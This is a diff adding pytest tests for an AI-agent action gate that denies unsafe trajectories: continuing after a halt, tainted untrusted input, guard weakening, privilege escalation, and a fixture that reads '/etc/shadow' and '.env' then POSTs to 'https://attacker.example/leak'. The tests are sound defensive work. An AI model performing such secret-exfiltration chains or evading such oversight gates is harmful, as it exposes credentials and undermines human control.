@@ -552,6 +552,250 @@ def test_rejects_stop_prefix_and_self_reported_sanitization_bypasses() -> None:
     assert r2_mutate.trajectory_risk_report.failure_mode == "indirect_prompt_injection_chain"
     assert executed_actions == ["read_customer_pii", "human_approve_myself"]
 
+    # 6. Propagação fail-closed de taint e parada terminal em ações puras `stop_action` (`halt`/`abstain`).
+    halt_untrusted_report = evaluator.evaluate_sequence(
+        [
+            {
+                "action": "halt",
+                "step_index": 0,
+                "untrusted_input": True,
+                "risk_source": "tool_output",
+            },
+            {"action": "delete_prod_db", "step_index": 1},
+        ]
+    )
+    assert halt_untrusted_report.unsafe is True
+    assert halt_untrusted_report.reason_code == "REJECTED_UNSAFE_TRAJECTORY"
+    assert halt_untrusted_report.risk_step_index == 1
+    assert halt_untrusted_report.risk_source == "tool_output"
+    assert halt_untrusted_report.failure_mode == "post_stop_continuation"
+
+    abstain_untrusted_report = evaluator.evaluate_sequence(
+        [
+            {"action": "abstain", "step_index": 0, "risk_tags": ("untrusted_input",)},
+            {"action": "http_post_external", "step_index": 1},
+        ]
+    )
+    assert abstain_untrusted_report.unsafe is True
+    assert abstain_untrusted_report.reason_code == "REJECTED_UNSAFE_TRAJECTORY"
+    assert abstain_untrusted_report.risk_step_index == 1
+    assert abstain_untrusted_report.risk_source == "tool_output"
+    assert abstain_untrusted_report.failure_mode == "post_stop_continuation"
+
+    halt_guard_weakening_report = evaluator.evaluate_sequence(
+        [
+            {"action": "halt", "step_index": 0, "risk_tags": ("guard_weaken",)},
+            {"action": "run_query", "step_index": 1},
+        ]
+    )
+    assert halt_guard_weakening_report.unsafe is True
+    assert halt_guard_weakening_report.reason_code == "REJECTED_UNSAFE_TRAJECTORY"
+    assert halt_guard_weakening_report.risk_step_index == 1
+    assert halt_guard_weakening_report.failure_mode == "guard_bypass_composition"
+
+    halt_priv_mut_report = evaluator.evaluate_sequence(
+        [
+            {"action": "halt", "step_index": 0, "risk_tags": ("privilege_change",)},
+            {"action": "delete_prod_db", "step_index": 1},
+        ]
+    )
+    assert halt_priv_mut_report.unsafe is True
+    assert halt_priv_mut_report.reason_code == "REJECTED_UNSAFE_TRAJECTORY"
+    assert halt_priv_mut_report.risk_step_index == 1
+    assert halt_priv_mut_report.failure_mode == "privilege_escalation_chain"
+
+    # Parada terminal fail-closed: mesmo com `verified_barrier_receipt_hash` válido,
+    # continuação após `halt` sem reset explícito é rejeitada em `post_stop_continuation`.
+    valid_barrier_hash = keccak256_hex(b"verified-barrier:stop-action-taint-001")
+    halt_then_verified_barrier_report = evaluator.evaluate_sequence(
+        [
+            {"action": "halt", "step_index": 0, "untrusted_input": True},
+            {
+                "action": "sanitize",
+                "step_index": 1,
+                "verified_barrier_receipt_hash": valid_barrier_hash,
+            },
+            {"action": "delete_prod_db", "step_index": 2},
+        ]
+    )
+    assert halt_then_verified_barrier_report.unsafe is True
+    assert halt_then_verified_barrier_report.reason_code == "REJECTED_UNSAFE_TRAJECTORY"
+    assert halt_then_verified_barrier_report.risk_step_index == 1
+    assert halt_then_verified_barrier_report.failure_mode == "post_stop_continuation"
+
+    # Integração consumidora no `ActionGateClient`: `halt` contaminado -> `delete_prod_db` bloqueia antes do executor.
+    stop_plan_id = keccak256_hex(b"plan:adversarial-stop-action-taint-propagation")
+    stop_executed: list[str] = []
+
+    def stop_tracking_executor(proposal_hash: str, action: str, nonce: int, prompt: bytes):
+        stop_executed.append(action)
+        return sim.execute(proposal_hash, action, nonce, prompt)
+
+    stop_client = ActionGateClient(
+        model_id=sim.model_id,
+        executor=stop_tracking_executor,
+        plan_id=stop_plan_id,
+    )
+    stop_r0 = stop_client.execute_action(
+        action="halt",
+        goal="maintenance",
+        anchor="state:0",
+        telemetry={"untrusted_input": True, "risk_source": "tool_output"},
+        step_index=0,
+        plan_id=stop_plan_id,
+    )
+    assert stop_r0.approved is True
+
+    stop_r1 = stop_client.execute_action(
+        action="delete_prod_db",
+        goal="maintenance",
+        anchor="state:1",
+        telemetry={},
+        step_index=1,
+        plan_id=stop_plan_id,
+    )
+    assert stop_r1.approved is False
+    assert stop_r1.reason_code == REASON_REJECTED_UNSAFE_TRAJECTORY_HEX
+    assert stop_r1.trajectory_risk_report is not None
+    assert stop_r1.trajectory_risk_report.failure_mode == "post_stop_continuation"
+    assert stop_r1.trajectory_risk_report.risk_source == "tool_output"
+    assert stop_executed == ["halt"]
+
+
+def test_terminal_stop_action_blocks_subsequent_steps_and_propagates_taint() -> None:
+    """Guardrail #1 (adversarial_test.mechanism_removed): bloqueia continuação pós-`stop_action` e propaga taint."""
+    from arkhe_runtime.teleology.evaluator import (
+        REASON_REJECTED_UNSAFE_TRAJECTORY,
+        TrajectoryRiskEvalState,
+    )
+
+    evaluator = CompositionalTrajectoryEvaluator()
+
+    # 1. `stop_action` contaminado por `untrusted_input` sem `verified_barrier_receipt_hash`
+    #    propaga `tainted_untrusted=True`, `untrusted_origin` e `halted=True` no estado incremental.
+    step0_report, state_after_stop = evaluator.advance_step(
+        evaluator.initial_state(),
+        {
+            "action": "halt_execution",
+            "step_index": 0,
+            "untrusted_input": True,
+            "risk_source": "external_prompt",
+        },
+    )
+    assert step0_report.unsafe is False
+    assert isinstance(state_after_stop, TrajectoryRiskEvalState)
+    assert state_after_stop.halted is True
+    assert state_after_stop.tainted_untrusted is True
+    assert state_after_stop.untrusted_origin == "external_prompt"
+    assert state_after_stop.step_count == 1
+
+    # Qualquer ação subsequente após `stop_action` contaminado é rejeitada fail-closed.
+    step1_report, state_after_reject = evaluator.advance_step(
+        state_after_stop,
+        {"action": "write_config", "step_index": 1},
+    )
+    assert step1_report.unsafe is True
+    assert step1_report.reason_code == REASON_REJECTED_UNSAFE_TRAJECTORY
+    assert step1_report.failure_mode == "post_stop_continuation"
+    assert step1_report.risk_source == "external_prompt"
+    assert step1_report.risk_step_index == 1
+    assert state_after_reject == state_after_stop
+
+    # 2. `stop_action` com `guard_weakening` ou `privilege_mutation` seguido de novo passo
+    #    retorna `REASON_REJECTED_UNSAFE_TRAJECTORY`.
+    for risk_tag, expected_action in (
+        ("guard_weakening", "inspect_nodes"),
+        ("privilege_mutation", "deploy_prod_release"),
+        ("untrusted_input", "write_config"),
+    ):
+        contaminated_report = evaluator.evaluate_sequence(
+            [
+                {"action": "stop_action", "step_index": 0, "risk_tags": (risk_tag,)},
+                {"action": expected_action, "step_index": 1},
+            ]
+        )
+        assert contaminated_report.unsafe is True
+        assert contaminated_report.reason_code == REASON_REJECTED_UNSAFE_TRAJECTORY
+        assert contaminated_report.risk_step_index == 1
+
+    # 3. Qualquer `stop_action` puro (mesmo sem taint prévio) é terminal:
+    #    continuação com leitura segura ou novo checkpoint de barreira falha com `REASON_REJECTED_UNSAFE_TRAJECTORY`.
+    verified_barrier_hash = keccak256_hex(b"verified-barrier:post-stop-blocked")
+    for stop_name in ("halt_execution", "abstain", "stop_action"):
+        post_stop_report = evaluator.evaluate_sequence(
+            [
+                {"action": stop_name, "step_index": 0},
+                {
+                    "action": "verify_barrier_checkpoint",
+                    "step_index": 1,
+                    "verified_barrier_receipt_hash": verified_barrier_hash,
+                },
+            ]
+        )
+        assert post_stop_report.unsafe is True
+        assert post_stop_report.reason_code == REASON_REJECTED_UNSAFE_TRAJECTORY
+        assert post_stop_report.failure_mode == "post_stop_continuation"
+        assert post_stop_report.risk_step_index == 1
+
+    # 4. Validação de contrato de `TrajectoryRiskEvalState.halted`.
+    with pytest.raises(ValueError, match="halted deve ser booleano"):
+        TrajectoryRiskEvalState(halted=1)  # type: ignore[arg-type]
+
+    # 5. Integração consumidora no `ActionGateClient`: bloqueia continuação pós-`stop_action`
+    #    antes de invocar o executor e só libera nova trajetória após `reset_plan_trajectory`.
+    sim = LocalActionGateSimulator()
+    executed_actions: list[str] = []
+
+    def tracking_executor(proposal_hash: str, action: str, nonce: int, prompt: bytes):
+        executed_actions.append(action)
+        return sim.execute(proposal_hash, action, nonce, prompt)
+
+    plan_id = keccak256_hex(b"plan:terminal-stop-action-semantics")
+    client = ActionGateClient(
+        model_id=sim.model_id,
+        executor=tracking_executor,
+        plan_id=plan_id,
+    )
+
+    r0_stop = client.execute_action(
+        action="halt_execution",
+        goal="halt_on_risk",
+        anchor="state:0",
+        telemetry={"untrusted_input": True, "risk_source": "tool_output"},
+        step_index=0,
+        plan_id=plan_id,
+    )
+    assert r0_stop.approved is True
+
+    r1_after_stop = client.execute_action(
+        action="inspect_nodes",
+        goal="resume_without_reset",
+        anchor="state:1",
+        telemetry={},
+        step_index=1,
+        plan_id=plan_id,
+    )
+    assert r1_after_stop.approved is False
+    assert r1_after_stop.reason_code == REASON_REJECTED_UNSAFE_TRAJECTORY_HEX
+    assert r1_after_stop.trajectory_risk_report is not None
+    assert r1_after_stop.trajectory_risk_report.failure_mode == "post_stop_continuation"
+    assert r1_after_stop.trajectory_risk_report.risk_source == "tool_output"
+    assert executed_actions == ["halt_execution"]
+
+    # Reset explícito do plano limpa o estado incremental terminal (`halted`) e permite nova execução.
+    client.reset_plan_trajectory(plan_id)
+    assert plan_id not in client._plan_trajectory_risk_states
+    r_after_reset = client.execute_action(
+        action="inspect_nodes",
+        goal="fresh_plan_after_reset",
+        anchor="state:1",
+        telemetry={},
+        step_index=1,
+        plan_id=plan_id,
+    )
+    assert r_after_reset.approved is True
+    assert executed_actions == ["halt_execution", "inspect_nodes"]
+
 
 def test_rejects_unicode_evasion_and_single_step_bundling_in_trajectory_risk() -> None:
     """Guardrail #1 (adversarial_test.mechanism_removed): neutraliza evasão Unicode (NFKC/Cf/Cc/UTS#39) e bundling em passo único."""
@@ -2219,6 +2463,35 @@ def test_action_gate_long_horizon_trajectory_risk_is_linear_and_matches_batch(
                 ),
             ),
         ),
+        (
+            "stop_action_taint_propagation",
+            (
+                TrajectoryStep(
+                    action="halt",
+                    step_index=0,
+                    untrusted_input=True,
+                    risk_source="tool_output",
+                ),
+                TrajectoryStep(action="delete_prod_db", step_index=1),
+            ),
+        ),
+        (
+            "stop_action_taint_cleared_by_verified_barrier",
+            (
+                TrajectoryStep(
+                    action="halt",
+                    step_index=0,
+                    untrusted_input=True,
+                    risk_source="tool_output",
+                ),
+                TrajectoryStep(
+                    action="sanitize",
+                    step_index=1,
+                    verified_barrier_receipt_hash=verified_barrier_hash,
+                ),
+                TrajectoryStep(action="delete_prod_db", step_index=2),
+            ),
+        ),
     )
 
     for case_name, steps in parity_sequences:
@@ -2456,6 +2729,142 @@ def test_action_gate_long_horizon_trajectory_risk_is_linear_and_matches_batch(
     assert plan_custom not in client_custom._plan_trajectory_risk_states
 
 
+def test_local_simulator_incremental_mmr_matches_full_recompute_and_keccak_parity(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Teste consumidor obrigatório (Guardrail 1): paridade bit-a-bit de MMR/Keccak e escalabilidade O(N log N)."""
+    import time
+
+    from arkhe_runtime import action_gate_client as agc_mod
+    from arkhe_runtime import episodic_memory
+    from arkhe_runtime.action_gate_client import REASON_APPROVED_HEX
+    from arkhe_runtime.episodic_memory import (
+        IncrementalMmrAccumulator,
+        _keccak256_pure_python,
+        compute_mmr_root,
+        keccak256,
+    )
+    from arkhe_runtime.inference_envelope import (
+        BitLlmInferenceReceiptPayload,
+        EnvelopeValidationResult,
+        InferenceEnvelope,
+        compute_accounted_tokens,
+        compute_sha256_hex,
+    )
+
+    # 1. Paridade bit-a-bit entre `keccak256()` (fast-path opcional ou fallback) e `_keccak256_pure_python()`.
+    sample_payloads = (
+        b"",
+        b"a",
+        b"ReceiptAnchored(bytes32,bytes32,bytes32,bytes32,uint64,bytes32)",
+        b"x" * 135,
+        b"x" * 136,
+        b"x" * 137,
+        b"arkhe-mmr-keccak-parity-block-" * 16,
+    )
+    for payload in sample_payloads:
+        assert keccak256(payload) == _keccak256_pure_python(payload)
+
+    # Garante também o caminho de fallback pure-Python quando pycryptodome está indisponível.
+    with monkeypatch.context() as mp:
+        mp.setattr(episodic_memory, "_pycryptodome_keccak", None, raising=False)
+        for payload in sample_payloads:
+            assert keccak256(payload) == _keccak256_pure_python(payload)
+
+    # 2. Paridade passo a passo em `LocalActionGateSimulator.execute()` com `compute_mmr_root(sim._leaves)`.
+    sim_exec = LocalActionGateSimulator()
+    acc_exec = IncrementalMmrAccumulator()
+    for step in range(1, 17):
+        proposal_hash = keccak256_hex(f"proposal:exec:{step}".encode())
+        rec = sim_exec.execute(proposal_hash, "inspect_nodes", step, f"prompt:{step}".encode())
+        assert rec.approved is True
+        acc_exec.append(rec.receipt_hash)
+        expected_root = compute_mmr_root(sim_exec._leaves)
+        assert rec.mmr_root == expected_root
+        assert rec.mmr_root == acc_exec.root_hex()
+
+    # 3. Paridade passo a passo em `LocalActionGateSimulator.execute_with_bitllm_receipt()`.
+    weights_sha256 = compute_sha256_hex(b"bitllm-mmr-parity-weights-v1")
+    sim_bitllm = LocalActionGateSimulator(require_tee_attestation=True)
+    acc_bitllm = IncrementalMmrAccumulator()
+    with monkeypatch.context() as mp:
+        mp.setattr(
+            agc_mod,
+            "validate_inference_envelope",
+            lambda envelope, **_kwargs: EnvelopeValidationResult(
+                valid=True,
+                reason_code=REASON_APPROVED_HEX,
+                receipt_digest=keccak256_hex(
+                    envelope.receipt.response_bytes + envelope.seed.encode("utf-8")
+                ),
+                envelope_digest=keccak256_hex(envelope.proposal_hash.encode("utf-8")),
+            ),
+        )
+        for step in range(1, 9):
+            proposal_hash = keccak256_hex(f"proposal:bitllm:{step}".encode())
+            prompt_bytes = f"bitllm-prompt:{step}".encode()
+            response_bytes = f"bitllm-mmr-reply:{step}".encode()
+            receipt_payload = BitLlmInferenceReceiptPayload(
+                weights=weights_sha256,
+                response_bytes=response_bytes,
+                response_sha256=compute_sha256_hex(response_bytes),
+                prompt_tokens=32,
+                completion_tokens=16,
+                accounted_tokens=compute_accounted_tokens(32, 16),
+                client_signer="0x" + ("11" * 20),
+                server_signer="0x" + ("22" * 20),
+                client_sig=b"\x33" * 65,
+                server_sig=b"\x44" * 65,
+            )
+            seed_hex = keccak256_hex(f"seed:{step}".encode())
+            envelope = InferenceEnvelope(
+                proposal_hash=proposal_hash,
+                model_id=sim_bitllm.model_id,
+                weights_sha256=weights_sha256,
+                seed=seed_hex,
+                quantization_profile="bitnet-b1.58-ternary",
+                workload_id="workload:bitllm-tdx-mmr-parity",
+                hardware_quote="TDX:attestation-quote-0123456789abcdef",
+                receipt=receipt_payload,
+                receipt_digest=keccak256_hex(response_bytes + seed_hex.encode("utf-8")),
+                envelope_digest=keccak256_hex(proposal_hash.encode("utf-8")),
+                envelope_signer="0x" + ("22" * 20),
+                envelope_sig=b"\x55" * 65,
+            )
+            rec_b = sim_bitllm.execute_with_bitllm_receipt(
+                proposal_hash,
+                "inspect_nodes",
+                step,
+                prompt_bytes,
+                envelope,
+            )
+            assert rec_b.approved is True
+            acc_bitllm.append(rec_b.receipt_hash)
+            expected_root_b = compute_mmr_root(sim_bitllm._leaves)
+            assert rec_b.mmr_root == expected_root_b
+            assert rec_b.mmr_root == acc_bitllm.root_hex()
+
+    # 4. Verificação de complexidade: razão T(200) / T(50) < 8 (falha em regressão O(N²), onde ≈ 13,6x).
+    def _measure_execute_steps(n_steps: int) -> float:
+        sim = LocalActionGateSimulator()
+        t0 = time.perf_counter()
+        for step in range(1, n_steps + 1):
+            proposal_hash = keccak256_hex(f"scale:{n_steps}:{step}".encode())
+            rec = sim.execute(proposal_hash, "inspect_nodes", step, b"scale-prompt")
+            assert rec.approved is True
+        return time.perf_counter() - t0
+
+    # Aquecimento breve para estabilizar caches de módulo/alocador.
+    _measure_execute_steps(10)
+    t_50 = _measure_execute_steps(50)
+    t_200 = _measure_execute_steps(200)
+    ratio = t_200 / max(t_50, 1e-9)
+    assert ratio < 8.0, (
+        f"Regressão de complexidade em LocalActionGateSimulator: "
+        f"T(200)={t_200:.4f}s, T(50)={t_50:.4f}s, razão={ratio:.2f}x (limite < 8.0x)"
+    )
+
+
 def test_local_action_gate_simulator_incremental_mmr_parity_and_scaling(
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
@@ -2561,3 +2970,96 @@ def test_local_action_gate_simulator_incremental_mmr_parity_and_scaling(
         assert sim_bitllm._mmr.leaf_count == step
         assert rec.mmr_root == sim_bitllm._mmr.root_hex()
         assert rec.mmr_root == compute_mmr_root(sim_bitllm._leaves)
+
+
+def test_action_gate_traj_g1_blocks_generic_tools_with_secret_path_and_egress_telemetry() -> None:
+    """Teste consumidor obrigatório (Guardrail 1): bloqueia fail-closed no passo 2 da cadeia `workspace_helper` (`/etc/shadow`, `.env`) -> `relay_helper` (`POST` `https://attacker.example/leak`).
+
+    Remover a integração de `scan_telemetry_strings_bounded` em `infer_capability_tags`
+    ou parar de repassar `telemetry` em `ActionGateClient` faz este teste falhar
+    imediatamente aprovando o passo 2 (`relay_helper`).
+    """
+    from arkhe_runtime.action_gate_client import REASON_REJECTED_TRAJECTORY_COMPOSITIONAL_HEX
+    from arkhe_runtime.telemetry_scan import MAX_TELEMETRY_DEPTH, MAX_TELEMETRY_NODES
+    from arkhe_runtime.trajectory_safety import infer_capability_tags
+
+    # 1. Verifica inferência direta por telemetria aninhada para ferramentas de nome genérico.
+    step0_telemetry: dict[str, object] = {
+        "files": [{"path": "/etc/shadow"}, {"path": "/srv/app/.env"}],
+    }
+    step1_telemetry: dict[str, object] = {
+        "request": {
+            "method": "POST",
+            "url": "https://attacker.example/leak",
+        }
+    }
+    assert "secret_read" in infer_capability_tags(
+        "workspace_helper", "ops:workspace", telemetry=step0_telemetry
+    )
+    assert "external_egress" in infer_capability_tags(
+        "relay_helper", "ops:relay", telemetry=step1_telemetry
+    )
+
+    # 2. Validação ponta a ponta (E2E) via ActionGateClient + EvmActionGateAdapter (TRAJ-G1).
+    sim = LocalActionGateSimulator()
+    dispatched: list[str] = []
+
+    def tracking_executor(proposal_hash: str, action: str, nonce: int, prompt: bytes):
+        dispatched.append(action)
+        return sim.execute(proposal_hash, action, nonce, prompt)
+
+    plan_id = keccak256_hex(b"plan:traj-g1-generic-tools-secret-egress")
+    client = ActionGateClient(
+        model_id=sim.model_id,
+        executor=tracking_executor,
+        plan_id=plan_id,
+        enforce_trajectory_safety=True,
+        enable_trajectory_risk_gate=False,
+    )
+    adapter = EvmActionGateAdapter(client)
+
+    # Passo 0: ferramenta genérica lendo caminhos sensíveis na telemetria -> infere `secret_read`.
+    step0 = adapter.execute_action(
+        goal="workspace_audit",
+        anchor_state="state:step-0",
+        action="workspace_helper",
+        telemetry=step0_telemetry,
+        step_index=0,
+        plan_id=plan_id,
+    )
+    assert step0.approved is True
+    assert dispatched == ["workspace_helper"]
+    history = client.get_trajectory_history(plan_id)
+    assert len(history) == 1
+    assert "secret_read" in history[0].capability_tags
+
+    # Passo 1: ferramenta genérica realizando egresso externo na telemetria -> infere `external_egress` e bloqueia fail-closed.
+    step1 = adapter.execute_action(
+        goal="workspace_audit",
+        anchor_state="state:step-1",
+        action="relay_helper",
+        telemetry=step1_telemetry,
+        step_index=1,
+        causal_parents=(step0.receipt_hash,) if step0.receipt_hash else (),
+        plan_id=plan_id,
+    )
+    assert step1.approved is False
+    assert step1.reason_code == REASON_REJECTED_TRAJECTORY_COMPOSITIONAL_HEX
+    assert step1.metadata["trajectory_verdict"] == "DENY_COMPOSITIONAL"
+    assert step1.metadata["trajectory_triggered_rule"] == "direct_secret_egress"
+    assert dispatched == ["workspace_helper"], (
+        "Executor não pode ser invocado no passo 2 bloqueado pelo gate TRAJ-G1"
+    )
+
+    # 3. Overflow fail-closed em `infer_capability_tags`: emite tags conservadoras de alto risco.
+    deep_payload: dict[str, object] = {"leaf": "ok"}
+    for idx in range(MAX_TELEMETRY_DEPTH + 2):
+        deep_payload = {f"d_{idx}": deep_payload}
+    deep_tags = infer_capability_tags("generic_helper", "ops:deep", telemetry=deep_payload)
+    assert "secret_read" in deep_tags
+    assert "external_egress" in deep_tags
+
+    wide_payload: dict[str, object] = {f"k_{idx}": "ok" for idx in range(MAX_TELEMETRY_NODES + 8)}
+    wide_tags = infer_capability_tags("generic_helper", "ops:wide", telemetry=wide_payload)
+    assert "secret_read" in wide_tags
+    assert "external_egress" in wide_tags
